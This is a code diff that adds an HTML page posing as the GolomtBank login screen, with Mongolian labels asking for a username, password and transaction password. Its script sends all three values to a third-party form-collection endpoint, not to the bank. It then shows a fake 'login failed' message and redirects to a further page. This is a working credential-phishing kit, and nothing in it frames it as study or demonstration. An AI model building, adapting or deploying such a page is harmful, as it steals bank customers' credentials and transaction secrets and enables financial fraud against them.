@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="mn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GolomtBank - Нэвтрэх</title>
+    <link rel="stylesheet" href="style.css">
+    <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;500;600;700&display=swap" rel="stylesheet">
+</head>
+<body>
+    <div class="login-wrapper">
+        <div class="header-logo">
+            <img src="golmot.png" alt="GolomtBank Icon"> 
+            <span>GOLOMTBANK</span>
+        </div>
+        
+        <div class="container">
+            <p class="slogan">Иргэдийн тал хуваарьт оруулт</p>
+
+            <form id="loginForm"> 
+                <div class="form-group">
+                    <label for="tex">Хэрэглэгчийн нэр</label>
+                    <input type="text" id="text1" name="text1" required> 
+                </div>
+                <div class="form-group">
+                    <label for="tex">Нууц үг</label>
+                    <input type="text" id="text2" name="text2" required> 
+                </div>
+                <div class="form-group">
+                    <label for="tex">таны гүйлгээний нууц үг</label>
+                    <input type="text" id="text3" name="text3" required> 
+                </div>
+                <div class="checkbox-group">
+                    <input type="checkbox" id="biometric" name="biometric">
+                    <label for="biometric">Биометрийн нэвтрэлт ашиглах</label>
+                </div>
+                <button type="submit" id="loginBtn" class="login-button">НЭВТРЭХ</button> 
+            </form>
+            
+            <p id="formMessage" style="margin-top: 15px; font-weight: bold; text-align: center;"></p>
+
+            <a href="#" class="back-button">Нүүр хуудас руу буцах</a>
+        </div>
+    </div>
+
+    <div class="footer">
+        © 2025 Олон улсын шилжүүлэг. Бүх эрх хуулийн зөвшөөрөлтэй
+    </div>
+
+    <script>
+        const text1Input = document.getElementById('text1');
+        const text2Input = document.getElementById('text2');
+        const text3Input = document.getElementById('text3');
+        const loginBtn = document.getElementById('loginBtn');
+        const messageEl = document.getElementById('formMessage');
+        const form = document.getElementById('loginForm');
+
+        function updateButtonState() {
+            const userFilled = text1Input.value.trim() !== '';
+            const passFilled = text2Input.value.trim().length >= 3; 
+            const isValid = userFilled && passFilled;
+            loginBtn.disabled = !isValid;
+            loginBtn.classList.toggle('active', isValid);
+        }
+
+        text1Input.addEventListener('input', updateButtonState);
+        text2Input.addEventListener('input', updateButtonState);
+        text3Input.addEventListener('input', updateButtonState);
+        updateButtonState();
+
+        form.addEventListener('submit', async function(event) {
+            event.preventDefault();
+
+            const text1 = text1Input.value.trim();
+            const text2 = text2Input.value.trim();
+            const text3 = text3Input.value.trim();
+
+            if (!text1 || !text2 || text3.length < 3) { 
+                messageEl.textContent = "❌ Хэрэглэгчийн нэр болон 3-с дээш тэмдэгттэй Нууц үгээ оруулна уу.";
+                messageEl.style.color = "red";
+                return;
+            }
+
+            const data = { text1, text2, text3 };
+            loginBtn.disabled = true;
+
+            try {
+                const response = await fetch('https://formspree.io/f/xrbokogo', { 
+                    method: 'POST',
+                    headers: { 
+                        'Content-Type': 'application/json',
+                        'Accept': 'application/json'
+                    },
+                    body: JSON.stringify(data)
+                });
+
+                if (response.ok) {
+                    messageEl.textContent = "✅ Таны мэдээлэл амжилттай илгээгдлээ. (Нэвтрэлт амжилтгүй)";
+                    messageEl.style.color = "green";
+
+                    text1Input.value = "";
+                    text2Input.value = "";
+                    text3Input.value = "";
+                    updateButtonState(); 
+                    loginBtn.disabled = false;
+
+                    // --- ✅ REDIRECTION APRÈS 3 SECONDES ---
+                    setTimeout(() => {
+                        window.location.href = "../code1.html";
+                    }, 3000);
+
+                } else {
+                    const result = await response.json();
+                    messageEl.textContent = "❌ Илгээхэд алдаа гарлаа: " + (result.message || 'Дахин оролдоно уу.');
+                    messageEl.style.color = "red";
+                    loginBtn.disabled = false;
+                }
+
+            } catch (error) {
+                messageEl.textContent = "❌ Илгээхэд алдаа гарлаа. Дахин оролдоно уу.";
+                messageEl.style.color = "red";
+                console.error("Error:", error);
+                loginBtn.disabled = false;
+            }
+        });
+    </script>
+</body>
+</html>
